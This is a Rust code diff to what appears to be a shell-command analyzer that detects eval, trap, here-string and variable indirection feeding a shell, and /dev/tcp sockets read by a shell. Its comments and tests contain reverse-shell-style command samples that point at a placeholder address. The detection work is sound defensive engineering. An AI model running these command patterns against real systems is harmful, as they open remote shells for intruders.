@@ -6,6 +6,7 @@ use super::extended::commands::{assigns, base, Cmd};
 use super::extended::secrets::names::reads_text;
 use super::procs::{is_shell, norm_name};
 use super::shells;
+use std::collections::HashSet;
 use std::ops::Range;
 use tripvex_common::ProcInfo;
 
@@ -55,33 +56,57 @@ pub(super) fn split(line: &str) -> Vec<Simple> {
 }
 
 fn commands(line: &str, most: usize) -> Vec<Simple> {
+    commands_in(line, most, DEEP)
+}
+
+fn commands_in(line: &str, most: usize, deep: u32) -> Vec<Simple> {
     let mut out = Vec::new();
     for s in parts(line, most) {
-        // `eval 'id; uname'`, `trap 'id; uname' EXIT`
-        let words = match s.words.first().map(|w| w.text.as_str()) {
-            Some("eval") => &s.words[1..],
-            Some("trap") if s.words.len() > 2 => &s.words[1..2],
-            _ => &[],
-        };
-        let rest: Vec<&str> = words.iter().map(|w| w.text.as_str()).collect();
-        let rest = rest.join(" ");
-        match !matches!(rest.as_str(), "" | "-") {
-            true => out.extend(parts(&rest, most)),
+        let words: Vec<&str> = s.words.iter().map(|w| w.text.as_str()).collect();
+        let rest = own_line(&words).map_or(String::new(), |r| words[r].join(" "));
+        // (`eval "$a"`: what that runs stands elsewhere.)
+        let variable = rest
+            .strip_prefix('$')
+            .is_some_and(|r| r.chars().all(|c| c.is_alphanumeric() || "_{}".contains(c)));
+        match deep > 0 && !(variable || matches!(rest.as_str(), "" | "-")) {
+            true => out.extend(commands_in(&rest, most, deep - 1)),
             false => out.push(s),
         }
     }
     out
 }
 
+/// The words that are a line for the shell itself: `eval 'id; uname'`,
+/// `trap 'id; uname' EXIT`, also behind `then`.
+fn own_line(words: &[&str]) -> Option<Range<usize>> {
+    const AHEAD: [&str; 10] = [
+        "then", "do", "else", "elif", "if", "while", "until", "!", "command", "builtin",
+    ];
+    let ahead = |w: &&&str| AHEAD.contains(&w.trim_start_matches('\\'));
+    let at = words.iter().take_while(ahead).count();
+    match *words.get(at)? {
+        "eval" => Some(at + 1..words.len()),
+        "trap" if words.len() > at + 2 => Some(at + 1..at + 2),
+        _ => None,
+    }
+}
+
 fn parts(line: &str, most: usize) -> Vec<Simple> {
     let mut out = pieces(line, most, DEEP);
-    // `{ id; }`
-    for s in &mut out {
-        let brackets = s.words.iter().take_while(|w| w.text == "{").count();
-        s.words.drain(..brackets);
-    }
+    out.iter_mut().for_each(Simple::without_brackets);
     out.retain(|s| !s.words.is_empty());
     out
+}
+
+impl Simple {
+    /// `{ id; }`
+    fn without_brackets(&mut self) {
+        let n = self.words.iter().take_while(|w| w.text == "{").count();
+        self.words.drain(..n);
+        for (_, word) in &mut self.quoted {
+            *word = word.saturating_sub(n);
+        }
+    }
 }
 
 /// (`commands_of` does not know quotes: made for configuration files, it would
@@ -484,57 +509,134 @@ pub(super) fn of_shell(cmdline: &str) -> Option<&str> {
 }
 
 /// The line with `_` for what stands in quotes, except where a shell is given
-/// it: `echo 'x | sh' | wc -c` runs no second shell. The name of a program
-/// loses its quotes: `'curl' x`.
+/// it: `echo 'x | sh' | wc -c` runs no second shell. Of such a line in the
+/// line, again only what it runs. The name of a program loses its quotes:
+/// `'curl' x`.
 pub(super) fn without_text(line: &str) -> String {
-    let all = pieces(line, usize::MAX, DEEP);
+    only_commands(line, DEEP)
+}
+
+fn only_commands(line: &str, deep: u32) -> String {
+    enum Put {
+        /// `_`
+        Nothing,
+        /// What stands there, without the quotes around it.
+        Plain,
+        Line(String),
+    }
+    let mut all = pieces(line, usize::MAX, DEEP);
+    all.iter_mut().for_each(Simple::without_brackets);
     let parts: Vec<Part> = all.iter().map(Part::of).collect();
-    let mut hide: Vec<(Range<usize>, bool)> = Vec::new();
-    for (i, s) in all.iter().enumerate() {
+    let for_a_shell = for_a_shell(&parts);
+    let c: Vec<char> = line.chars().collect();
+    let mut put: Vec<(Range<usize>, Put)> = Vec::new();
+    for (i, s) in all.iter().enumerate().filter(|(_, s)| !s.quoted.is_empty()) {
         let words: Vec<&str> = s.words.iter().map(|w| w.text.as_str()).collect();
+        // The words that are lines for a shell, and those lines.
+        let mut lines: Vec<(Range<usize>, String)> = Vec::new();
         let next = parts[i + 1..].iter().take_while(|c| c.after == "|");
-        let says = parts[i].says().is_some() && next.into_iter().any(Part::takes_lines);
-        let at = line_in(&words);
+        let says = parts[i].says();
+        if let Some(says) = says.filter(|_| next.into_iter().any(Part::takes_lines)) {
+            lines.push((0..words.len(), says));
+        } else if let Some(r) = own_line(&words) {
+            lines.push((r.clone(), words[r].join(" ")));
+        } else if let Some(at) = line_in(&words) {
+            lines.push((at..at + 1, words[at].to_string()));
+        }
+        for (at, w) in words.iter().enumerate() {
+            if let Some(rest) = w.strip_prefix("<<<").filter(|_| parts[i].takes_lines()) {
+                let next = words.get(at + 1).filter(|_| rest.is_empty());
+                let text = next.map_or(rest, |w| w);
+                lines.push((at..at + 1 + usize::from(next.is_some()), text.into()));
+            }
+            if let Some((_, text)) = kept(w).filter(|(n, _)| for_a_shell.contains(n)) {
+                lines.push((at..at + 1, text.into()));
+            }
+        }
         let program = Cmd::of(words.clone());
         let program = program.program().map(|(_, a)| words.len() - a.len() - 1);
-        let runs = |word: usize| match words.first() {
-            Some(&"eval") => true,
-            Some(&"trap") => word == 1,
-            _ => at == Some(word),
-        };
+        let mut begun: Vec<usize> = Vec::new();
         for (r, word) in &s.quoted {
-            let lines = s
-                .words
-                .get(*word)
-                .is_some_and(|w| w.text.starts_with("<<<"))
-                || (word.checked_sub(1).and_then(|w| s.words.get(w)))
-                    .is_some_and(|w| w.text == "<<<");
-            if !(says || runs(*word) || lines && parts[i].takes_lines()) {
-                hide.push((r.clone(), program == Some(*word)));
+            let Some(l) = lines.iter().position(|(words, _)| words.contains(word)) else {
+                let sign = |c: &char| c.is_alphanumeric() || "_./-${}".contains(*c);
+                let around = (r.start.checked_sub(1).map(|i| c[i]), c.get(r.end).copied());
+                let quotes = around.0 == around.1 && matches!(around.0, Some('"' | '\''));
+                let plain = program == Some(*word) && quotes && r.start < r.end;
+                put.push(match plain && c[r.clone()].iter().all(sign) {
+                    true => (r.start - 1..r.end + 1, Put::Plain),
+                    false => (r.clone(), Put::Nothing),
+                });
+                continue;
+            };
+            if deep == 0 {
+                continue;
+            }
+            if begun.contains(&l) {
+                put.push((r.clone(), Put::Line(String::new())));
+                continue;
+            }
+            begun.push(l);
+            let text = only_commands(&lines[l].1, deep - 1);
+            // (As it stands there, where nothing is hidden in it.)
+            if !text.chars().eq(c[r.clone()].iter().copied()) {
+                put.push((r.clone(), Put::Line(text)));
             }
         }
     }
-    hide.sort_by_key(|(r, _)| r.start);
-    let c: Vec<char> = line.chars().collect();
-    for (r, plain) in &mut hide {
-        let sign = |c: &char| c.is_alphanumeric() || "_./-${}".contains(*c);
-        let around = (r.start.checked_sub(1).map(|i| c[i]), c.get(r.end).copied());
-        let quotes = around.0 == around.1 && matches!(around.0, Some('"' | '\''));
-        *plain &= quotes && r.start < r.end && c[r.clone()].iter().all(sign);
-    }
-    let mut hide = hide.into_iter().peekable();
+    put.sort_by_key(|(r, _)| r.start);
     let mut out = String::with_capacity(line.len());
-    for (i, c) in c.iter().enumerate() {
-        while hide
-            .next_if(|(r, plain)| r.end + usize::from(*plain) <= i)
-            .is_some()
-        {}
-        match hide.peek() {
-            Some((r, false)) if r.start <= i => out.push('_'),
-            // (Its quotes stand around it.)
-            Some((r, true)) if i + 1 == r.start || i == r.end => {}
-            _ => out.push(*c),
+    let mut at = 0;
+    for (r, put) in put {
+        out.extend(&c[at.min(r.start)..r.start]);
+        match put {
+            Put::Nothing => out.extend(r.clone().map(|_| '_')),
+            Put::Plain => out.extend(&c[r.start + 1..r.end - 1]),
+            Put::Line(text) if text.is_empty() => {}
+            Put::Line(text) => {
+                out.push(' ');
+                out.push_str(&text);
+            }
         }
+        at = r.end;
+    }
+    out.extend(&c[at..]);
+    out
+}
+
+/// `NAME=TEXT`
+fn kept(w: &str) -> Option<(&str, &str)> {
+    w.split_once('=').filter(|_| assigns(w))
+}
+
+/// The variables whose text a shell runs, or that say where it reads:
+/// `a='...'; eval "$a"`, `a=/dev/tcp/192.0.2.1/443; sh <$a`.
+fn for_a_shell<'a>(all: &'a [Part<'a>]) -> HashSet<&'a str> {
+    fn names(w: &str) -> impl Iterator<Item = &str> {
+        w.split('$').skip(1).map(|w| {
+            let w = w.trim_start_matches(['{', '!']);
+            let end = w.find(|c: char| !(c.is_ascii_alphanumeric() || c == '_'));
+            &w[..end.unwrap_or(w.len())]
+        })
+    }
+    let mut out: HashSet<&str> = HashSet::new();
+    // Does a command from there on run what it reads? And one in its pipe?
+    let (mut later, mut piped) = (false, false);
+    for c in all.iter().rev() {
+        let runs = c.runs();
+        later |= runs;
+        let given = match own_line(&c.words) {
+            _ if piped => 0..c.words.len(),
+            Some(words) => words,
+            None => line_in(&c.words).map_or(0..0, |at| at..at + 1),
+        };
+        out.extend(c.words[given].iter().flat_map(|w| names(w)));
+        out.extend(c.to.iter().filter(|_| later).flat_map(|r| names(r.to)));
+        for (name, text) in c.words.iter().filter_map(|w| kept(w)) {
+            if out.contains(name) {
+                out.extend(names(text));
+            }
+        }
+        piped = c.after == "|" && (runs || piped);
     }
     out
 }
@@ -646,6 +748,7 @@ fn sockets_in(line: &str, deep: u32) -> Sockets {
     }
     let all = commands(line, usize::MAX);
     let all: Vec<Part> = all.iter().map(Part::of).collect();
+    let for_a_shell = for_a_shell(&all);
     let mut worst = Sockets::Harmless;
     for (i, c) in all.iter().enumerate() {
         // `bash -c '...'`, `echo '...' | sh`, `sh <<< '...'`
@@ -668,12 +771,17 @@ fn sockets_in(line: &str, deep: u32) -> Sockets {
             }
         }
         // `. /dev/tcp/192.0.2.1/443`, `a=/dev/tcp/192.0.2.1/443; sh <$a`
-        let named = |w: &&str| DEVICES.iter().any(|d| w.starts_with(d));
-        let kept = |w: &&str| assigns(w) && DEVICES.iter().any(|d| w.contains(d));
-        if c.words.iter().any(named) && c.runs()
-            || c.words.iter().any(kept) && all.iter().any(Part::runs)
-        {
+        let named = |w: &str| DEVICES.iter().any(|d| w.starts_with(d));
+        if c.words.iter().any(|w| named(w)) && c.runs() {
             worst = Sockets::Runs;
+        }
+        for (name, text) in c.words.iter().filter_map(|w| kept(w)) {
+            if for_a_shell.contains(name) {
+                worst = worst.max(match named(text) {
+                    true => Sockets::Runs,
+                    false => sockets_in(text, deep - 1),
+                });
+            }
         }
     }
     worst
@@ -914,7 +1022,17 @@ mod tests {
             ("'a' 'b' | \"c\"", "a '_' | c"),
             ("echo 'a | b' | sh", "echo 'a | b' | sh"),
             ("sh x 'a | b' && y", "sh x '_____' && y"),
-            ("sh -c 'a \"$1\"' sh 'b | c'", "sh -c 'a \"$1\"' sh '_____'"),
+            (
+                "sh -c 'a \"$1\"' sh 'b | c'",
+                "sh -c ' a \"__\"' sh '_____'",
+            ),
+            (
+                "eval 'x '\"'\"'a | sh'\"'\"",
+                "eval ' x '______''\"\"''\"\"",
+            ),
+            ("{ then eval 'a | sh'; }", "{ then eval 'a | sh'; }"),
+            ("a='b | sh'; x \"$a\"", "a='______'; x \"__\""),
+            ("a='b | sh'; eval \"$a\"", "a='b | sh'; eval \"$a\""),
             ("x $'a\\'b' c", "x $'____' c"),
             ("x <<E; y\na | 'b'\nE\nz", "x <<E; y\n________E\nz"),
             ("sh <<E\na | x 'b'\nE\nz", "sh <<E\na | x '_'\nE\nz"),
@@ -1001,6 +1119,11 @@ mod tests {
             "sh;",
             "x>y|",
             "echo /dev/tcp/>y;./y;",
+            "a='/dev/tcp/$a';eval $a;",
+            "eval 'a' \"'b'\" ",
+            "echo 'a'|x|",
+            "then sh -c 'sh -c \"'",
+            "a=/dev/tcp/;sh<$a$b;",
             "echo /dev/tcp/|sh|",
         ] {
             let began = std::time::Instant::now();
